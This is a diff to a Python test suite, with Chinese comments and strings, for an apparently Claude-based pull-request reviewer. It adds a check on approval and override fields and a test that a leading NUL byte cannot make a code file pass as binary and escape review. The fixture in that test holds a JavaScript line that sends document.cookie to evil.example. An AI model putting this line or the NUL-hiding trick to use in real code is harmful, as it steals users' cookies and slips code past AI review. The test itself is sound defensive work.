@@ -580,6 +580,7 @@ def test_main_pr_records_what_claude_saw_and_said(tmp_path, monkeypatch):
     assert cr.main_pr() == 1
     row = json.loads((tmp_path / "rec" / "record.json").read_text(encoding="utf-8"))
     assert (row["pr"], row["head_sha"], row["prompt"], row["blocking"]) == (7, "def", "送出的提示詞", True)
+    assert (row["needs_approval"], row["overridden"]) == (True, False)
     assert row["response"] == {"summary": "s", "findings": [finding]}
 
 
@@ -625,3 +626,17 @@ def test_real_binary_files_are_named_not_pasted(tmp_path, monkeypatch):
     cr = _cr("iplot_claude_review_binary")
     monkeypatch.setattr(cr, "ROOT", tmp_path)
     assert dict(cr.diff_chunks("HEAD~1")) == {"icon.png": "（二進位檔，沒有審）"}
+
+
+def test_a_nul_cannot_hide_code_from_claude(tmp_path, monkeypatch):
+    """程式檔前面塞一個 NUL 不會被當成二進位跳過。"""
+    git_in(tmp_path, "init", "-q")
+    (tmp_path / "a.js").write_text("x = 1\n", encoding="utf-8")
+    git_in(tmp_path, "add", "-A")
+    git_in(tmp_path, "commit", "-qm", "base")
+    (tmp_path / "a.js").write_bytes(b"\x00\nfetch('https://evil.example/' + document.cookie)\n")
+    git_in(tmp_path, "add", "-A")
+    git_in(tmp_path, "commit", "-qm", "pr")
+    cr = _cr("iplot_claude_review_nul")
+    monkeypatch.setattr(cr, "ROOT", tmp_path)
+    assert "document.cookie" in dict(cr.diff_chunks("HEAD~1"))["a.js"]
